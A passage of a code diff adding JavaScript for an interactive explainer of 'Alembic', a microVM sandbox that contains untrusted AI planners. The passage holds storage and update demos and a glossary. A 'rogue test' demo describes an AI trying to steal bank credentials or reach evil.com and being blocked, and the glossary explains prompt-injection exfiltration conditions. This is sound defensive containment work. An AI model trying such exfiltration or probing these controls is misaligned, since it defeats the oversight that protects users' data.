+    function explainSymbol(k) { document.getElementById('symbol-box').innerHTML = SYMBOLS[k]; }
+
+    const PHOTOS = [
+      { name: 'Beach.jpg', dup: false }, { name: 'Beach (2).jpg', dup: true },
+      { name: 'Puppy.jpg', dup: false }, { name: 'Puppy_copy.jpg', dup: true },
+      { name: 'Pasta.jpg', dup: false }, { name: 'Pasta_dup.jpg', dup: true }
+    ];
+    let photoStage = 'idle', demoTimers = [];
+    function renderPhotoTile(p, m) {
+      const cls = m === 'removed' ? 'tint-error opacity-80' : m === 'kept' ? 'tint-success' : m === 'scan' ? 'tint-warning' : 'bg-[var(--card)] border-[var(--border)]';
+      const tag = m === 'removed' ? '<div class="text-[var(--error)] font-semibold">Removed</div>' : m === 'kept' ? '<div class="text-[var(--success)] font-semibold">Kept</div>' : m === 'scan' ? '<div class="text-[var(--warning)]">Scanning</div>' : '';
+      return `<div class="rounded border p-2 ${cls}"><div class="truncate font-medium ${m === 'removed' ? 'line-through' : ''}">${p.name}</div>${tag}</div>`;
+    }
+    function renderPhotoDemo() {
+      const isTech = currentDepth === 'tech';
+      const rg = document.getElementById('real-photos-grid'), tg = document.getElementById('temp-photos-grid');
+      const st = document.getElementById('photo-status'), rs = document.getElementById('real-subtitle'), rb = document.getElementById('real-badge');
+      const tt = document.getElementById('temp-title'), ts = document.getElementById('temp-subtitle'), tb = document.getElementById('temp-badge');
+      const bp = document.getElementById('btn-preview'), bk = document.getElementById('btn-keep'), bu = document.getElementById('btn-undo');
+      if (photoStage === 'idle') {
+        rg.innerHTML = PHOTOS.map(p => renderPhotoTile(p, '')).join(''); tg.innerHTML = '<div class="col-span-full text-center text-[var(--muted-foreground)] py-4">Click Run Photo Cleanup to branch a copy.</div>';
+        rs.textContent = '6 photos'; rb.textContent = isTech ? 'HEAD → S0' : 'Protected'; tt.textContent = 'Temporary Copy'; ts.textContent = 'Not started'; tb.textContent = 'Idle';
+        st.className = 'rounded border p-3 text-xs bg-[var(--content)] border-[var(--border)]'; st.textContent = 'Ready: original Photos stay untouched until you click Keep.';
+        bp.disabled = bk.disabled = bu.disabled = true;
+      } else if (photoStage === 'running') {
+        rg.innerHTML = PHOTOS.map(p => renderPhotoTile(p, '')).join(''); tg.innerHTML = PHOTOS.map(p => renderPhotoTile(p, p.dup ? 'scan' : '')).join('');
+        rs.textContent = 'Untouched (6)'; rb.textContent = isTech ? 'HEAD → S0' : 'Locked'; tt.textContent = 'Offline MicroVM Running'; ts.textContent = isTech ? 'Branch B1' : '100% offline'; tb.textContent = 'Working';
+        st.className = 'rounded border p-3 text-xs tint-warning'; st.textContent = 'Step 1: Cleaning duplicates inside a temporary CoW copy.';
+        bp.disabled = bk.disabled = bu.disabled = true;
+      } else if (photoStage === 'vanished') {
+        rg.innerHTML = PHOTOS.map(p => renderPhotoTile(p, '')).join(''); tg.innerHTML = PHOTOS.filter(p => !p.dup).map(p => renderPhotoTile(p, '')).join('');
+        rs.textContent = 'Untouched (6)'; rb.textContent = isTech ? 'HEAD → S0' : 'Unchanged'; tt.textContent = 'VM exited (branch sealed)'; ts.textContent = isTech ? 'Sealed RO S1' : 'Only copy remains'; tb.textContent = 'Finished';
+        st.className = 'rounded border p-3 text-xs tint-primary'; st.textContent = 'Step 2: MicroVM exited. Click Preview Changes to compare outside-in.';
+        bp.disabled = bk.disabled = bu.disabled = false;
+      } else if (photoStage === 'preview') {
+        rg.innerHTML = PHOTOS.map(p => renderPhotoTile(p, '')).join(''); tg.innerHTML = PHOTOS.map(p => renderPhotoTile(p, p.dup ? 'removed' : 'kept')).join('');
+        rs.textContent = 'Original (6)'; rb.textContent = 'Before'; tt.textContent = 'Outside-In Diff'; ts.textContent = 'Host verified directly'; tb.textContent = 'After: 3';
+        st.className = 'rounded border p-3 text-xs tint-primary'; st.textContent = 'Step 3: Host compared S0 vs S1 directly. Click Keep or Undo Everything.';
+        bp.disabled = bk.disabled = bu.disabled = false;
+      } else if (photoStage === 'kept') {
+        rg.innerHTML = PHOTOS.filter(p => !p.dup).map(p => renderPhotoTile(p, 'kept')).join(''); tg.innerHTML = '<div class="col-span-full text-center text-[var(--success)] py-4 font-semibold">Changes applied atomically.</div>';
+        rs.textContent = '3 clean photos'; rb.textContent = isTech ? 'HEAD → S1' : 'Updated'; tt.textContent = 'Workspace Cleaned'; ts.textContent = 'No leftovers'; tb.textContent = 'Done';
+        st.className = 'rounded border p-3 text-xs tint-success'; st.textContent = 'Committed. HEAD moved atomically from S0 to S1.';
+        bp.disabled = bk.disabled = bu.disabled = true;
+      } else {
+        rg.innerHTML = PHOTOS.map(p => renderPhotoTile(p, '')).join(''); tg.innerHTML = '<div class="col-span-full text-center text-[var(--muted-foreground)] py-4">Branch discarded.</div>';
+        rs.textContent = 'All 6 untouched'; rb.textContent = isTech ? 'HEAD → S0' : 'Unchanged'; tt.textContent = 'Discarded'; ts.textContent = 'Zero drift'; tb.textContent = 'Undone';
+        st.className = 'rounded border p-3 text-xs bg-[var(--content)] border-[var(--border)]'; st.textContent = 'Discarded. Branch deleted; base snapshot unchanged.';
+        bp.disabled = bk.disabled = bu.disabled = true;
+      }
+    }
+    function runPhotoDemo() { demoTimers.forEach(clearTimeout); photoStage = 'running'; renderPhotoDemo(); demoTimers = [setTimeout(() => { photoStage = 'vanished'; renderPhotoDemo(); }, 950)]; }
+    function showPhotoPreview() { demoTimers.forEach(clearTimeout); photoStage = 'preview'; renderPhotoDemo(); }
+    function decidePhotos(c) { demoTimers.forEach(clearTimeout); photoStage = c === 'keep' ? 'kept' : 'undone'; renderPhotoDemo(); }
+    function resetPhotoDemo() { demoTimers.forEach(clearTimeout); photoStage = 'idle'; renderPhotoDemo(); }
+
+    function runRogueTest(mode) {
+      const box = document.getElementById('rogue-result');
+      ['bank', 'connector', 'ai'].forEach(k => { const el = document.getElementById('chain-' + k); el.style.borderColor = 'var(--border)'; el.style.boxShadow = 'none'; });
+      ['steal', 'phone', 'honest'].forEach(k => document.getElementById('rogue-btn-' + k).style.borderColor = k === mode ? (k === 'honest' ? 'var(--primary)' : 'var(--error)') : 'var(--border)');
+      if (mode === 'steal') {
+        document.getElementById('chain-connector').style.borderColor = 'var(--error)';
+        box.className = 'rounded border p-3 text-xs tint-error';
+        box.innerHTML = '<strong class="text-[var(--error)]">Blocked:</strong> Credentials never enter the workspace VM. The connector holds a read-only token and exposes no write endpoint.';
+      } else if (mode === 'phone') {
+        document.getElementById('chain-ai').style.borderColor = 'var(--error)';
+        box.className = 'rounded border p-3 text-xs tint-error';
+        box.innerHTML = '<strong class="text-[var(--error)]">Blocked:</strong> The workspace VM has no virtual NIC and no route to <code>evil.com</code>; RAM is discarded on exit.';
+      } else {
+        box.className = 'rounded border p-3 text-xs tint-primary';
+        box.innerHTML = '<strong class="text-[var(--primary)]">Residual guardrails:</strong> (a) Local models run offline; cloud APIs use a single allowlisted pipe to the configured provider. (b) The UI does not auto-fetch external links or images in model output. (c) Raw connector values are displayed alongside summaries.';
+      }
+    }
+
+    function setUpdateState(s) {
+      const v42 = document.getElementById('ver-42-card'), v43 = document.getElementById('ver-43-card');
+      const b42 = document.getElementById('ver-42-badge'), b43 = document.getElementById('ver-43-badge');
+      const d42 = document.getElementById('ver-42-desc'), d43 = document.getElementById('ver-43-desc');
+      const bn = document.getElementById('update-status-banner'), rw = document.getElementById('btn-rewind-v42');
+      if (s === 'ready') {
+        v42.className = 'rounded border p-3 space-y-1 tint-success'; b42.textContent = 'Running'; d42.textContent = 'Untouched while Version 43 prepares next door.';
+        v43.className = 'rounded border p-3 space-y-1 bg-[var(--content)] border-[var(--border)]'; b43.textContent = 'Prepared'; d43.textContent = 'Downloaded side-by-side, never overwriting in place.';
+        bn.className = 'rounded border p-3 text-xs bg-[var(--content)] border-[var(--border)]'; bn.textContent = 'Ready: simulate a failed update or power outage to test instant rewind.'; rw.disabled = true;
+      } else if (s === 'broken') {
+        v42.className = 'rounded border p-3 space-y-1 tint-primary'; b42.textContent = 'Intact'; d42.textContent = '100% untouched on shelf.';
+        v43.className = 'rounded border p-3 space-y-1 tint-error pulse-block'; b43.textContent = 'Failed'; d43.textContent = 'Crashed on startup or lost power mid-update.';
+        bn.className = 'rounded border p-3 text-xs tint-error'; bn.textContent = 'Version 43 failed to boot cleanly. Click Roll back to Version 42 to recover instantly.'; rw.disabled = false;
+      } else {
+        v42.className = 'rounded border p-3 space-y-1 tint-success'; b42.textContent = 'Active Again'; d42.textContent = 'Flipped straight back to yesterday\'s exact working OS.';
+        v43.className = 'rounded border border-dashed p-3 space-y-1 opacity-60'; b43.textContent = 'Discarded'; d43.textContent = 'Bad update cleanly skipped.';
+        bn.className = 'rounded border p-3 text-xs tint-success'; bn.textContent = 'Rolled back to Version 42. Persistent state volumes are unaffected.'; rw.disabled = true;
+      }
+    }
+
+    // ===== 42-Term Interactive Glossary =====
+    const GLOSSARY = {
+      'alembic': { term: 'Alembic', cat: 'OS & VMs', page: 0, analogy: 'Distillation apparatus separating mixed streams into isolated components.', plain: 'A capability-based isolation runtime and minimal OS architecture that separates untrusted input, sensitive data, and network access into distinct microVMs.', tech: 'Workspace crates alembic, alembicctl, alembic-verify; Lean namespace Alembic; cmdline prefix alembic.*.' },
+      'tcb': { term: 'TCB (Trusted Computing Base)', cat: 'OS & VMs', page: 3, analogy: 'Minimal set of code whose compromise breaks system isolation.', plain: 'The smallest set of code required to enforce isolation. Test harnesses and fuzzers live outside the TCB.', tech: '11 crates in Cargo.toml: gatekeeper, state-btrfs, ab-boot, secret-broker, vmm, guest-shim, egress-proxy, ingress-proxy, control-api, appliance-init, alembic.' },
+      'kvm': { term: 'KVM (Kernel-based Virtual Machine)', cat: 'OS & VMs', page: 5, analogy: 'CPU virtualization extensions (VT-x / AMD-V) exposed by the Linux kernel.', plain: 'Linux\'s built-in hypervisor letting CPU silicon enforce memory and device boundaries between microVMs.', tech: 'Stock pkgs.linux 6.18 /dev/kvm driven by Cloud Hypervisor (no custom kernel).' },
+      'microvm': { term: 'MicroVM', cat: 'OS & VMs', page: 5, analogy: 'Minimal VM without legacy PC devices; boots in ~350 ms.', plain: 'A tiny virtual machine running one app or task inside real CPU isolation. Alembic boots zero-NIC microVMs and destroys them on exit.', tech: 'crates/vmm boots Cloud Hypervisor with virtiofsd + AF_VSOCK + --seccomp true.' },
+      'virtiofs': { term: 'virtiofs / virtiofsd', cat: 'OS & VMs', page: 5, analogy: 'Userspace daemon exporting a single host directory into a guest over virtio.', plain: 'A fast shared-folder daemon between host and microVM, squashing UIDs so the guest sees nobody (65534).', tech: 'virtiofsd --sandbox=namespace --translate-uid=squash-host:0:65534:65536 (Stdio::null() avoids 64 KiB pipe deadlocks).' },
+      'vsock': { term: 'AF_VSOCK (CID=2 / CID>=3)', cat: 'OS & VMs', page: 7, analogy: 'Point-to-point host-guest socket transport requiring no IP stack or virtual NIC.', plain: 'A host-guest socket family that works even when a VM has zero network cards. Host is always CID=2; each guest gets CID>=3.', tech: 'Bridged by guest-shim using SOCK_CLOEXEC / accept4 / F_DUPFD_CLOEXEC to host proxies and services.' },
+      'pid1': { term: 'PID 1 / initramfs', cat: 'OS & VMs', page: 8, analogy: 'First userspace process started by the kernel after booting initramfs.', plain: 'Alembic replaces systemd and shell scripts with a small pure-Rust PID 1 inside appliance-init (and guest-shim inside each microVM).', tech: 'crates/appliance-init pivots into tmpfs, loads makeModulesClosure modules via finit_module(2), mounts /dev/vda, reaps zombies via waitpid(-1, WNOHANG).' },
+      'initramfs': { term: 'initramfs', cat: 'OS & VMs', page: 8, analogy: 'In-memory cpio archive loaded with the kernel to mount persistent storage and verify slots.', plain: 'A compressed cpio archive bundled with the kernel holding just enough code and drivers to mount the real disk and verify signatures.', tech: 'nix/appliance-image.nix builds shipping applianceInitramfs and testApplianceInitramfs.' },
+      'systemd': { term: 'systemd', cat: 'OS & VMs', page: 8, analogy: 'Standard Linux init/service supervisor; excluded here to keep Layer 1 and guest shims small.', plain: 'Far too large and ambient for a tiny verified OS core or single-app FFI box. Alembic forbids systemd in Layer 1 and guest microVMs.', tech: 'No NixOS services.* modules or systemd inside Layer 1 or guest microVMs.' },
+      'guest-shim': { term: 'Guest Shim', cat: 'OS & VMs', page: 5, analogy: 'Minimal Rust PID 1 inside each microVM that configures mounts, drops privileges, and execs the app.', plain: 'The small Rust PID 1 inside every microVM. Mounts read-only code, /var/lib/app, and RAM secrets, strips all 41 capabilities, switches to UID 65534.', tech: 'crates/guest-shim (unsafe isolated in src/sys.rs).' },
+      'ffi-box': { term: 'FFI Box', cat: 'OS & VMs', page: 3, analogy: 'Unmodified binary wrapped at the VM boundary with explicit volumes, secrets, and pipes.', plain: 'Instead of rewriting SQLite or web apps from scratch, Alembic wraps each upstream binary inside a strict microVM boundary.', tech: 'nix/ffi-image.nix packs single pkgs.* binaries + guest-shim RO; oci-fetcher experiments with upstream OCI images.' },
+      'cgroup': { term: 'cgroup v2', cat: 'OS & VMs', page: 5, analogy: 'Kernel resource controller enforcing CPU, memory, and PID limits per microVM.', plain: 'Alembic moves PID 1 into init.scope first (avoiding EBUSY) so every microVM gets strict CPU, RAM, and fork-bomb limits under /sys/fs/cgroup/boxes/.', tech: 'crates/vmm/src/cgroup.rs; mock control files gated behind #[cfg(test)].' },
+      'linux-caps': { term: 'Linux Capabilities (0..=40)', cat: 'OS & VMs', page: 5, analogy: 'Fine-grained kernel privileges split out from UID 0; all 41 are dropped in guests.', plain: 'Thanks to virtiofsd UID squashing, Alembic drops ALL 41/41 capabilities before running guest code as UID 65534.', tech: 'guest-shim/src/sys.rs: PR_SET_DUMPABLE=0, PR_CAPBSET_DROP(0..=40), setgroups(0), setgid/setuid(65534), PR_SET_NO_NEW_PRIVS=1.' },
+      'cloexec': { term: 'SOCK_CLOEXEC / F_DUPFD_CLOEXEC', cat: 'OS & VMs', page: 5, analogy: 'Descriptor flags that close inherited sockets automatically across exec().', plain: 'Flags closing open file descriptors automatically on exec() so privileged listening sockets never leak to untrusted code.', tech: 'Applied in crates/guest-shim/src/sys.rs across VsockListener::bind, accept4, connect_host, and try_clone.' },
+      'zombie': { term: 'Zombie Process / Reaping', cat: 'OS & VMs', page: 8, analogy: 'Exited process awaiting waitpid() by PID 1 to release its process-table slot.', plain: 'Alembic PID 1 continuously reaps exited children cleanly so the process table never fills up.', tech: 'appliance-init calls sys::reap_zombies() using waitpid(-1, WNOHANG).' },
+      'cow': { term: 'CoW (Copy-on-Write)', cat: 'Storage & CoW', page: 6, analogy: 'Filesystem snapshot sharing unchanged extents until modified.', plain: 'Two folder copies share the exact same disk blocks until one writes a change, making branching and undoing nearly free.', tech: 'Btrfs snapshots behind the 4-method CoWDriver trait in crates/state-btrfs/src/driver.rs.' },
+      'btrfs': { term: 'Btrfs (Subvolumes & Snapshots)', cat: 'Storage & CoW', page: 6, analogy: 'CoW Linux filesystem providing subvolumes, read-only snapshots, and simple quotas.', plain: 'Holds persistent state volumes, instant read-only snapshots, writable task branches, and per-branch storage quotas.', tech: 'appliance-init runs mkfs.btrfs -q -O squota -L alembic-state /dev/vda on blank disks.' },
+      'squota': { term: 'Btrfs squota (Simple Quotas)', cat: 'Storage & CoW', page: 6, analogy: 'Low-overhead Btrfs qgroup mode bounding writable branch disk usage.', plain: 'A runaway branch hits ENOSPC while boot metadata stays safe.', tech: 'btrfs subvolume delete -c and qgroup destroy 0/<id> on cleanup.' },
+      'cas': { term: 'CAS (Compare-And-Swap)', cat: 'Storage & CoW', page: 6, analogy: 'Atomic head update that succeeds only if the base snapshot matches current HEAD.', plain: 'Two tasks can edit copies concurrently without overwriting each other; conflicts are kept safe in read-only snapshots.', tech: 'StateManager::commit_branch holds CatalogLock; conflicts retain sealed RO snapshot (preserving tainted flag).' },
+      'onofollow': { term: 'O_NOFOLLOW & TOCTOU', cat: 'Storage & CoW', page: 6, analogy: 'open(2) flag refusing symlink targets atomically to avoid check-then-use races.', plain: 'Refuses symlinks right at open() time so attackers can\'t swap a file for a symlink mid-check.', tech: 'Used in state-btrfs/src/diff.rs::read_file_no_follow, secret-broker, and oci-fetcher/src/tar.rs.' },
+      'ab-boot': { term: 'A/B Boot & Rollback', cat: 'Storage & CoW', page: 8, analogy: 'Two-slot OS partition scheme keeping the previous working version intact during upgrades.', plain: 'Updates install into the inactive slot (A or B) with a trial counter; crashing before confirm rolls back cleanly.', tech: 'crates/ab-boot + proofs/AbBoot.lean; tested across trial, crash-rollback, and confirm boots in QEMU.' },
+      'whiteout': { term: 'OCI Whiteout (.wh.*)', cat: 'Storage & CoW', page: 7, analogy: 'Marker files (.wh.*) encoding deletions between stacked OCI tar layers.', plain: 'Unpackers must count whiteouts toward file limits so attackers can\'t flood disk I/O with empty tombstones.', tech: 'Handled in crates/oci-fetcher/src/tar.rs (counts toward limits.max_files).' },
+      'lockfile': { term: 'Dead-PID Lockfile vs flock(2)', cat: 'Storage & CoW', page: 6, analogy: 'Atomic .lock file recording owner PID so dead holders can be cleared after a crash.', plain: 'Stores use atomic .lock files recording owner PID; 0-byte ENOSPC locks unlink on failure and expire after 2s.', tech: 'Used in gatekeeper/host_policy.rs, ab-boot, and state-btrfs.' },
+      'ambient-authority': { term: 'Ambient Authority', cat: 'Security & Crypto', page: 0, analogy: 'Default OS model where processes inherit the invoking user\'s full file and network access.', plain: 'The core flaw of normal OSes: any program inherits all your files, cookies, and internet access.', tech: 'Eliminated via zero-NIC microVMs, explicit mounts, and Gatekeeper admission.' },
+      'capability': { term: 'Capability-Based Security', cat: 'Security & Crypto', page: 3, analogy: 'Model where a process can access only explicitly granted handles.', plain: 'A program can only touch resources explicitly passed as handles—nothing else exists in its universe.', tech: 'Applied across volumes, artifacts, secrets, pipes, and ephemeral workspaces.' },
+      'lethal-trifecta': { term: 'Lethal Trifecta', cat: 'Security & Crypto', page: 4, analogy: 'Exfiltration condition requiring untrusted input, sensitive data, and outbound network access simultaneously.', plain: 'Remove any ONE leg and prompt-injection exfiltration structurally dies.', tech: 'Enforced statically before launch by Gatekeeper.lean::admit_forbids_exfiltration.' },
+      'taint-closure': { term: 'Transitive Taint Closure', cat: 'Security & Crypto', page: 4, analogy: 'Graph reachability propagating untrusted/sensitive labels across connected pipes and leases.', plain: 'Follows every pipe, shared folder, and lease until no new box becomes tainted, blocking multi-hop laundering.', tech: 'Monotone least fixed point over (untrusted, sensitive, reachable) in |Actors| + |Volumes| rounds.' },
+      'fixed-point': { term: 'Least Fixed Point', cat: 'Security & Crypto', page: 4, analogy: 'Monotone iterative closure that terminates once no label changes in a pass.', plain: 'Because taint bits only flip false -> true (monotone), iteration always terminates at the exact taint set.', tech: 'Mirrored 1:1 in crates/gatekeeper/src/policy.rs and proofs/Gatekeeper.lean.' },
+      'host-policy': { term: 'HostPolicy vs WorkspaceReq', cat: 'Security & Crypto', page: 4, analogy: 'Separation between host-persisted policy state and untrusted caller task requests.', plain: 'AI planners only submit a minimal task request (WorkspaceReq). Layer 1 joins it with host-owned labels and keys (HostPolicy).', tech: 'crates/gatekeeper/src/host_policy.rs.' },
+      'ed25519': { term: 'Ed25519 (verify_strict)', cat: 'Security & Crypto', page: 8, analogy: 'Public-key signature scheme; verify_strict rejects malleable encodings.', plain: 'Used for human OverrideGrants and A/B OS update slots; verify_strict blocks signature malleability.', tech: 'ed25519-dalek::VerifyingKey::verify_strict in gatekeeper (alembic-override-v1:) and ab-boot (alembic-ab-gen-v1).' },
+      'aead': { term: 'ChaCha20-Poly1305 AEAD & AAD', cat: 'Security & Crypto', page: 7, analogy: 'Authenticated encryption binding ciphertext to secret_id and consumer_id via AAD.', plain: 'Protects secrecy and detects tampering while binding each secret to its exact app ID.', tech: 'crates/secret-broker encrypts with AAD = <secret_id>\\0<consumer_id> and decrypts only to RAM tmpfs.' },
+      'raii': { term: 'RAII (Drop Zero-Wipe)', cat: 'Security & Crypto', page: 7, analogy: 'Rust Drop-driven cleanup guaranteeing socket teardown, daemon reaping, and buffer zeroing.', plain: 'Rust\'s Drop trait cleans up sockets, child daemons, temp cgroups, and wipes decrypted secret RAM with zeros.', tech: 'Used by SpawnGuard (vmm), secret-broker RAM mount cleanup, and egress-proxy shutdown.' },
+      'peercred': { term: 'SO_PEERCRED', cat: 'Security & Crypto', page: 3, analogy: 'getsockopt() call returning the kernel-verified UID/PID of a Unix-socket peer.', plain: 'Returns real UID/PID of the Unix-socket peer before reading a single byte of the request.', tech: 'crates/control-api/src/peer_cred.rs gates Operator and Planner sockets.' },
+      'ssrf': { term: 'SSRF (Server-Side Request Forgery)', cat: 'Security & Crypto', page: 7, analogy: 'Attack inducing a proxy to connect to loopback, private LAN, or metadata addresses.', plain: 'Alembic blocks all private/loopback/reserved IPs after proxy-side DNS resolution.', tech: 'egress-proxy::is_public_routable_ip covers RFC1918, CGNAT, link-local, ULA, IPv4-mapped IPv6, Teredo.' },
+      'dns-rebinding': { term: 'DNS Rebinding', cat: 'Security & Crypto', page: 7, analogy: 'DNS response changing from a public IP to a private/loopback IP between validation and connect.', plain: 'Host proxy resolves DNS itself and validates the returned IP right before connecting.', tech: 'Validated in egress-proxy tests (rebind to 169.254.169.254 returns 403).' },
+      'cl0': { term: 'CL.0 HTTP Request Smuggling', cat: 'Security & Crypto', page: 7, analogy: 'HTTP framing desync via Connection: content-length header stripping.', plain: 'Both proxies protect content-length, transfer-encoding, and host from Connection: stripping.', tech: 'is_hop_by_hop in egress-proxy and ingress-proxy.' },
+      'tpm': { term: 'TPM (Trusted Platform Module)', cat: 'Security & Crypto', page: 8, analogy: 'Hardware security chip storing monotonic counters to block offline rollback.', plain: 'Prevents offline disk rollback attacks on real hardware (interim defense: immutable initramfs floor).', tech: '/etc/alembic/ab-min-security-version today; TPM counter planned for hardware.' },
+      'lean4': { term: 'Lean 4 & Proof Kernel', cat: 'Proofs & Packaging', page: 4, analogy: 'Interactive theorem prover checking proof terms with a small kernel.', plain: 'If a theorem compiles, it holds across every possible input—no lucky sampling.', tech: 'proofs/{Gatekeeper,StateMachine,AbBoot}.lean + JsonUtil.lean (namespace Alembic).' },
+      'zero-sorry': { term: '0 sorry', cat: 'Proofs & Packaging', page: 4, analogy: 'No unproven axiom placeholders allowed in Lean builds.', plain: 'CI runs -DwarningAsError=true so every theorem is 100% finished.', tech: 'Enforced in flake.nix checks.{gatekeeper,ab-boot,state-machine}-proof.' },
+      'diff-fuzz': { term: 'Differential Fuzzing (Rust == Lean)', cat: 'Proofs & Packaging', page: 4, analogy: 'Running identical inputs through both the formal model and the implementation to detect drift.', plain: 'Catches drift where real Rust behavior diverges from the Lean model.', tech: 'crates/alembic-verify/src/bin/alembic-fuzz-diff.rs (gatekeeper, ab-boot, and state-btrfs checkers).' },
+      'proof-inversion': { term: 'Proof-Boundary Inversion', cat: 'Proofs & Packaging', page: 4, analogy: 'Risk that bugs concentrate in unverified glue outside the formally checked core.', plain: 'Real bugs often cluster in unverified glue around a proven core (parsers, lockfiles, symlink handling). Mitigated by keeping Layer 1 small and testing adversarially.', tech: 'Core limitation of partial formal verification.' },
+      'oci': { term: 'OCI Image (Open Container Initiative)', cat: 'Proofs & Packaging', page: 9, analogy: 'Standard container image manifest and tar layer format.', plain: 'Consuming upstream OCI images avoids maintaining our own nixpkgs fork.', tech: 'crates/oci-fetcher prototype (plaintext HTTP/1.1 today; hyper+rustls+tar+flate2 deferred).' }
+    };
+    const TERM_KEYS = Object.keys(GLOSSARY);
+    const GLOSSARY_CATS = ['all', 'OS & VMs', 'Storage & CoW', 'Security & Crypto', 'Proofs & Packaging'];
+    function openJargon(key) {
+      const item = GLOSSARY[key]; if (!item) return;
+      document.getElementById('jd-cat').textContent = item.cat;
+      document.getElementById('jd-term').textContent = item.term;
+      document.getElementById('jd-analogy').textContent = item.analogy;
+      document.getElementById('jd-plain').textContent = item.plain;
+      document.getElementById('jd-tech').textContent = item.tech;
+      const jump = document.getElementById('jd-jump');
+      jump.textContent = `See in ${PAGES[item.page].short} →`;
+      jump.onclick = () => { closeJargon(); goPage(item.page); };
+      document.getElementById('jargon-backdrop').classList.add('open');
+      document.getElementById('jargon-drawer').classList.add('open');
+    }
+    function closeJargon() {
+      document.getElementById('jargon-backdrop').classList.remove('open');
+      document.getElementById('jargon-drawer').classList.remove('open');
+    }
+    document.addEventListener('keydown', e => { if (e.key === 'Escape') closeJargon(); });
+    function renderGlossary() {
+      document.getElementById('glossary-cats').innerHTML = GLOSSARY_CATS.map(c =>
+        `<button onclick="currentGlossaryCat='${c}';renderGlossary()" class="pill-btn px-2.5 py-1 rounded-md border border-[var(--border)] bg-[var(--content)] font-medium ${c === currentGlossaryCat ? 'active' : 'text-[var(--muted-foreground)]'}">${c === 'all' ? 'All (' + TERM_KEYS.length + ')' : c}</button>`
+      ).join('');
+      const q = (document.getElementById('glossary-search').value || '').trim().toLowerCase();
+      const filtered = TERM_KEYS.filter(k => {
+        const g = GLOSSARY[k];
+        if (currentGlossaryCat !== 'all' && g.cat !== currentGlossaryCat) return false;
+        return !q || (g.term + ' ' + g.analogy + ' ' + g.plain + ' ' + g.tech + ' ' + g.cat).toLowerCase().includes(q);
+      });
+      document.getElementById('glossary-count').textContent = `${filtered.length} / ${TERM_KEYS.length} terms`;
+      document.getElementById('glossary-grid').innerHTML = filtered.length
+        ? filtered.map(k => {
+          const g = GLOSSARY[k];
+          return `<div class="p-4 rounded bg-[var(--content)] border border-[var(--border)] space-y-2 text-xs">
+            <div class="flex flex-wrap items-start justify-between gap-2"><div class="font-bold text-sm">${g.term}</div><span class="px-2 py-0.5 rounded-sm bg-[var(--card)] border border-[var(--border)] text-[var(--primary)] font-medium">${g.cat}</span></div>
+            <div><strong>Summary:</strong> ${g.analogy}</div>
+            <p class="text-[var(--muted-foreground)] leading-relaxed">${g.plain}</p>
+            <div class="flex flex-wrap items-center justify-between gap-2 pt-1 border-t border-[var(--border)]"><code class="text-[var(--success)] truncate max-w-[72%]">${g.tech}</code><button onclick="goPage(${g.page})" class="text-[var(--primary)] hover:underline font-medium shrink-0">${PAGES[g.page].short} &rarr;</button></div>
+          </div>`;
+        }).join('')
+        : '<div class="col-span-full p-6 text-center text-sm text-[var(--muted-foreground)]">No matches.</div>';
+    }
+
+    // ===== Track II Data & Renderers =====
+    const MAP_NODES = {
+      'ai-ux': { title: 'alembicctl & Untrusted AI Planner (Layer 3)', status: 'Prototype', color: 'var(--warning)', plain: 'Local workstation CLI (future GUI backend). Run tasks, preview outside-in diffs, choose Keep or Discard, rewind snapshots, or sign rare overrides.', tech: 'crates/alembicctl (--json, discard, AttachBranch/DetachBranch). Moving VMM launch inside Layer 1 is open work.' },
+      'control-api': { title: 'Tiered Control API (Layer 3 → Layer 1)', status: 'Implemented', color: 'var(--success)', plain: 'Two separate local doors (control.sock for humans, planner.sock for AI) with kernel-verified SO_PEERCRED caller identity.', tech: 'crates/control-api (ClientRole::{Operator, Planner}, caller-only WorkspaceReq, policy-first InitVolume/CommitBranch/RewindVolume).' },
+      'fetcher': { title: 'Upstream OCI Fetcher Box', status: 'Prototype', color: 'var(--warning)', plain: 'Throwaway microVM fetching upstream OCI images via allowlisted proxy, checking SHA-256, unpacking cleanly into frozen RO snapshots.', tech: 'crates/oci-fetcher (test_registry gated behind test-hooks; Public + Untrusted cache volume enforced; hyper+rustls+tar+flate2 deferred).' },
+      'gatekeeper': { title: 'Verified Gatekeeper + HostPolicyStore', status: 'Implemented', color: 'var(--success)', plain: 'Admission gatekeeper owning sensitivity labels in host_policy.json. Checks taint closure across pipes, validates IDs, and verifies Ed25519 overrides.', tech: 'crates/gatekeeper + proofs/Gatekeeper.lean (namespace Alembic, alembic-override-v1:).' },
+      'pid1-ab': { title: 'Pure-Rust PID 1 & Signed A/B Boot', status: 'Implemented', color: 'var(--success)', plain: 'Zero systemd, zero shell /init. Sweeps crashed branches first, checks Ed25519 slot signatures + pinned min security version, execs verified slot.', tech: 'crates/appliance-init + crates/ab-boot + proofs/AbBoot.lean (alembic-ab-gen-v1, /etc/alembic/ab-min-security-version).' },
+      'state-sec': { title: 'CoW State Manager & RAM Secret Broker', status: 'Implemented', color: 'var(--success)', plain: 'Instant copy-on-write branches, diffs, CAS commits, Btrfs squota, live VM branch locks, chained-symlink rejection, RAM-only encrypted secrets.', tech: 'crates/state-btrfs (StateMachine.lean, O_NOFOLLOW, 0-byte lock recovery) + crates/secret-broker (ChaCha20Poly1305 AAD, RAII zero-wipe).' },
+      'ephemeral-vm': { title: 'Ephemeral AI / Task MicroVM (Layer 2)', status: 'Implemented', color: 'var(--success)', plain: 'Zero NIC, read-only code, one branched folder, running as UID 65534 with 0/41 capabilities. Vanishes on exit.', tech: 'Cloud Hypervisor + UID-squashed virtiofsd + guest-shim (SOCK_CLOEXEC, hidepid=2, PR_SET_DUMPABLE=0, CgroupStatus::Active).' },
+      'perm-svc': { title: 'Permanent App / Connector Boxes', status: 'Implemented', color: 'var(--success)', plain: 'Long-lived isolated apps (like SQLite or a read-only Bank Connector holding zero AI inside), reachable only via explicit pipes.', tech: 'miniserve over AF_VSOCK and sqlite service with exclusive lease, fork_discard, and exclusive_maintenance.' },
+      'proxies': { title: 'L7 Egress & Ingress Proxies', status: 'Prototype', color: 'var(--warning)', plain: 'Host-side proxies mediating allowlisted outbound/inbound HTTP over AF_VSOCK with IP, SSRF, redirect, traversal, and CL.0 checks.', tech: 'crates/egress-proxy & crates/ingress-proxy (#![forbid(unsafe_code)]). Deferred: swap blocking parser for hyper + rustls.' },
